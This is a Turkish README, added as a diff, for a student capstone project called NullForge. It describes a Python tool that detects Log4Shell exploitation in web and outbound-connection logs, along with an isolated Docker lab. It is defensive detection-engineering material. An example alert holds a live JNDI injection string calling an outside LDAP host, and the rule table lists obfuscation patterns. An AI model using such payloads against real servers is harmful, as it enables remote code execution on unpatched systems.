@@ -1,0 +1,175 @@
+# NullForge — Log4Shell Tespit Aracı
+
+> *Break assumptions. Forge resilience.*
+> Geri Dön ve Durdur · Bireysel Bitirme Projesi
+
+**Olay:** Log4Shell · CVE-2021-44228 · Apache Log4j 2 · Aralık 2021
+**ATT&CK:** T1190 — Exploit Public-Facing Application
+**Tür:** Purple team / tespit mühendisliği · izole laboratuvar
+**Dil:** Python 3.10+ (yalnızca standart kütüphane)
+
+> ⚠️ **Etik çerçeve:** Bu depodaki tüm saldırı adımları yalnızca **izole,
+> internete kapalı bir Docker laboratuvarında** ve kendi kurduğunuz hedeflere
+> karşı çalıştırılır. Gerçek sistemler, kurum ağı veya internet **hedef
+> alınmaz**. Gerçek zararlı yazılım indirilmez/çalıştırılmaz; saldırı
+> simüle edilir. Araç tamamen **savunma** amaçlıdır.
+
+---
+
+## 1. Araç ne yapar?
+
+`detector.py`, bir web sunucusunun **HTTP erişim loglarını** ve **giden
+bağlantı kayıtlarını** okuyup Log4Shell sömürüsüne ait izleri **JSON alarm**
+olarak üretir. Hiçbir saldırı gerçekleştirmez.
+
+### 4 tespit kuralı
+
+| # | Kural | Tür | ATT&CK | Ne yakalar? |
+|---|-------|-----|--------|-------------|
+| 1 | `jndi_signature` | İmza | T1190 | Loglarda açık `${jndi:...}` kalıbı |
+| 2 | `jndi_obfuscation` | İmza | T1190 | Gizlenmiş/encode edilmiş jndi (`${lower:}`, `${::-}`, URL-encode) |
+| 3 | `jndi_burst` | Eşik/davranış | T1190 | Tek IP'den kısa sürede çok jndi denemesi (tarama) |
+| 4 | `outbound_ldap_rmi` | Davranış | T1190 | Uygulama sürecinden beklenmeyen giden LDAP/RMI (başarılı callback) |
+
+> Yönerge **en az 3 kural** (biri imza, biri davranış/eşik) istiyor; burada
+> 2 imza + 2 davranış/eşik = **4 kural** var.
+
+### Alarm formatı (her alarm bir JSON nesnesi)
+
+```json
+{
+  "timestamp": "2021-12-10T13:45:30+00:00",
+  "source": "sample_data/attack_access.log:4",
+  "rule_name": "jndi_signature",
+  "attack_technique": "T1190",
+  "severity": "high",
+  "evidence": "[user_agent='${jndi:ldap://45.155.205.233:1389/Exploit}'] src_ip=45.155.205.233"
+}
+```
+
+---
+
+## 2. Hızlı başlangıç (lab olmadan, örnek veriyle)
+
+Araç ek paket gerektirmez. Sadece Python 3.10+ yeterli.
+
+```powershell
+# Saldırılı veriyi tara (4 kural da ateşlenir)
+python detector.py --input sample_data\attack_access.log --conn sample_data\attack_conn.log --pretty
+
+# Temiz veriyi tara (0 alarm — yanlış pozitif yok)
+python detector.py --input sample_data\clean_access.log --conn sample_data\clean_conn.log
+
+# Alarmları JSON dosyasına yaz
+python detector.py --input sample_data\attack_access.log --out alarms.json
+```
+
+### Testler
+
+```powershell
+python -m pytest -v          # pytest varsa
+python tests\test_detector.py  # pytest yoksa
+```
+
+Beklenen: **9/9 test geçer.** Saldırılı veri 4 kuralı da tetikler, temiz veri
+hiç alarm üretmez.
+
+---
+
+## 3. Gerçek lab ile (Docker)
+
+İzole laboratuvar: zafiyetli uygulama + pasif LDAP gözlemcisi. İkisi de
+internete kapalı `labnet` ağında çalışır.
+
+```powershell
+docker compose pull          # imajları önce çek
+docker compose up -d         # lab'ı ayağa kaldır
+.\lab\attack_replay.ps1      # saldırıyı izole hedefte yeniden canlandır
+# Linux/macOS: bash lab/attack_replay.sh
+
+# Üretilen gerçek callback logunu tara
+python detector.py --conn lab\out\conn.log --pretty
+
+docker compose down          # lab'ı kapat
+```
+
+- **Zafiyetli uygulama:** `ghcr.io/christophetd/log4shell-vulnerable-app`
+  (bilinen, açık kaynak Log4Shell demo uygulaması).
+- **fake-ldap:** Gelen bağlantıyı yalnızca **kaydeder**, hiçbir payload/kod
+  servis etmez — yani RCE gerçekleşmez, sadece callback davranışı gözlemlenir.
+
+---
+
+## 3.5. NullForge masaüstü arayüzü (bonus)
+
+Komut satırının yanında, aynı tespit motorunu kullanan koyu temalı bir
+PySide6 paneli de var.
+
+```powershell
+pip install PySide6
+python nullforge_gui.py
+```
+
+- Erişim/bağlantı logunu seç → **Taramayı Başlat**.
+- Üst sayaçlar: Toplam / Critical / High / Medium / Low / tetiklenen kural.
+- Bulgular tablosu + sağda **Kanıt/Detay** paneli (ATT&CK, kaynak, ham kanıt).
+- "Örnek saldırı verisini yükle" ile tek tıkla demo, "JSON dışa aktar" ile kayıt.
+
+> Arayüz detector.py'yi **import eder**; tespit mantığı tek yerde (DRY).
+> Yönergedeki "basit bir web paneli" bonusunun masaüstü karşılığıdır.
+
+## 4. Komut satırı seçenekleri
+
+```
+--input, -i     HTTP erişim logu (combined format)
+--conn, -c      Giden bağlantı logu (opsiyonel)
+--out, -o       Alarmları JSON dizi olarak dosyaya yaz
+--pretty        İnsan-okur özet
+--threshold     jndi_burst eşiği (varsayılan 5)
+--window        jndi_burst zaman penceresi/sn (varsayılan 60)
+```
+
+---
+
+## 5. Bilinen sınırlamalar
+
+- `jndi_burst` zaman pencere mantığı log zaman damgasının ayrıştırılabilmesine
+  dayanır; farklı log formatlarında zaman damgası okunamazsa yalın sayıya düşer.
+- `outbound_ldap_rmi` kuralı port listesine dayanır; saldırgan
+  standart olmayan bir callback portu (örn. 8080) kullanırsa bu kural kaçırabilir
+  — bu yüzden HTTP tarafındaki imza/obfuscation kuralları ile birlikte çalışır
+  (katmanlı savunma).
+- Araç log tabanlıdır; şifreli (TLS) içerikteki payload'u göremez. Gerçek
+  dünyada WAF/ters proxy loglarının çözülmüş hali beslenmelidir.
+- `jndi_obfuscation` normalizasyonu tam bir Log4j yorumlayıcısı değildir;
+  tespit için yeterli ama atlatma günü yeni varyantlar eklenebilir (bkz.
+  `docs/04-atlatma-oz-degerlendirme.md`).
+
+---
+
+## 6. Proje yapısı
+
+```
+cyberlab_final/
+├── detector.py                 # tespit aracı (4 kural) — çekirdek motor
+├── nullforge_gui.py            # NullForge PySide6 masaüstü paneli
+├── requirements.txt
+├── docker-compose.yml          # izole lab
+├── lab/
+│   ├── Dockerfile
+│   ├── fake_ldap_listener.py   # pasif LDAP/RMI gözlemcisi
+│   ├── attack_replay.ps1 / .sh # izole hedefte saldırı replay
+│   └── out/                    # üretilen conn.log (git'e girmez)
+├── sample_data/
+│   ├── attack_access.log / attack_conn.log   # saldırılı veri
+│   └── clean_access.log  / clean_conn.log    # temiz veri
+├── tests/test_detector.py
+└── docs/
+    ├── 01-EkA-olay-analizi.md
+    ├── 02-tasarim-ve-mimari.md
+    ├── 03-tespit-sonuc-tablosu.md
+    ├── 04-atlatma-oz-degerlendirme.md
+    ├── 05-EkB-final-rapor.md
+    ├── 06-sunum.md
+    └── hoca-sorulari.md
+```
